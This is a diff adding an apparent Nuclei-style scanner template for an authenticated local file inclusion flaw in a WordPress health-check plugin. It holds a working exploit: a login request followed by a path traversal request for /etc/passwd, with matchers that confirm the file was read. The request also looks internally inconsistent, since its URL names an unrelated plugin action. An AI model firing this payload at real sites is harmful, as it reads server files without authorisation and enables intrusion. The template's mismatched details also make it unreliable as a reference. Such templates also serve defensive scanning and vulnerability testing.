@@ -1,0 +1,55 @@
+id: health-check-lfi
+info:
+  name: WordPress Health Check & Troubleshooting <1.24 - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - wp
+  - wordpress
+  - wp-plugin
+  - authenticated
+  - lfr
+  - wpscan
+  - vuln
+requests:
+- raw:
+  - 'POST /wp-login.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Origin: {{RootURL}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    log={{username}}&pwd={{password}}&wp-submit=Log+In&testcookie=1
+
+    '
+  - 'POST /wp-admin/admin-ajax.php?action=wprss_fetch_items_row_action HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    action=health-check-view-file-diff&file=../../../../../../etc/passwd
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
